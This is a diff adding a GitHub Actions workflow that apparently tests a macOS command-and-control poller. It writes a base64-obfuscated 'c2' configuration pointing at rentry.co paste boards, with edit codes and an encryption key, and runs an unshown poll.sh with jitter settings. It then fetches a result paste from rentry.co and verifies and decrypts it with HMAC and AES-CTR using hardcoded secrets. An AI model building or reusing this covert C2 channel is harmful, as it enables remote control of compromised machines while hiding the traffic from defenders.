@@ -1,0 +1,32 @@
+name: rentry-mac
+on:
+  workflow_dispatch: {}
+jobs:
+  mac:
+    runs-on: macos-14
+    timeout-minutes: 10
+    steps:
+      - uses: actions/checkout@v4
+      - name: run
+        run: |
+          mkdir -p "$RUNNER_TEMP/c2"
+          echo 'QkFTRV9VUkw9aHR0cHM6Ly9yZW50cnkuY28KQk9BUkQ9YTU5anQxdXd3N3lwCkJPQVJEX0NPREU9bTphS3c1b0FyT01lZzJxdXk0dzRCWmZuaFhXcHRSb3FiUApSRVNVTFQ9d3dqMHRiMWRzNWtqClJFU1VMVF9DT0RFPW06anVFSDRUbDhISzF3UWpVSEJjTVJJUGtWZksxTG9yUDYKS0VZPTI2YWY2NjhiZGIzY2M4ZWZjMjgxNWFiM2Y5YTQyYjg5ZDI5NWY0ZjNkNTU1MWU5MjI4ZjJmMDRiZmZjZGI3NDUKSU5UPTU0MDAKSklUVEVSPTU0MDAKQ0FQVENIQV9DT0RFPQo=' | base64 -d > "$RUNNER_TEMP/c2/c2.env"
+          cp mac/poll.sh "$RUNNER_TEMP/c2/poll.sh"
+          chmod 700 "$RUNNER_TEMP/c2/poll.sh"
+          cd "$RUNNER_TEMP/c2"
+          INT=0 JITTER=1 sh poll.sh || true
+      - name: read result
+        run: |
+          sleep 2
+          R=$(curl -sS -X POST "https://rentry.co/api/fetch/wwj0tb1ds5kj" -d "edit_code=9JAXOieL5MfKR3okftBMGfKp6Z9GIPNF4EuJZONF")
+          T=$(printf '%s' "$R" | sed -n 's/^.*"text": "\([^"]*\)".*$/\1/p')
+          N=$(printf '%s' "$T" | cut -d'|' -f1)
+          M=$(printf '%s' "$T" | cut -d'|' -f2)
+          B=$(printf '%s' "$T" | cut -d'|' -f3)
+          echo "seq=$N"
+          MK=$(printf mac | openssl dgst -sha256 -hmac "26af668bdb3cc8efc2815ab3f9a42b89d295f4f3d5551e9228f2f04bffcdb745" | awk '{print $NF}')
+          C=$(printf 'v1|%s|%s' "$N" "$B" | openssl dgst -sha256 -hmac "$MK" | awk '{print $NF}')
+          [ "$M" = "$C" ] && echo MAC-OK || echo MAC-NG
+          K=$(printf 'r|k|%s' "$N" | openssl dgst -sha256 -hmac "26af668bdb3cc8efc2815ab3f9a42b89d295f4f3d5551e9228f2f04bffcdb745" | awk '{print $NF}')
+          IV=$(printf 'r|i|%s' "$N" | openssl dgst -sha256 -hmac "26af668bdb3cc8efc2815ab3f9a42b89d295f4f3d5551e9228f2f04bffcdb745" | awk '{print $NF}' | cut -c1-32)
+          printf '%s' "$B" | openssl enc -d -base64 -A | openssl enc -d -aes-256-ctr -K "$K" -iv "$IV" -nosalt
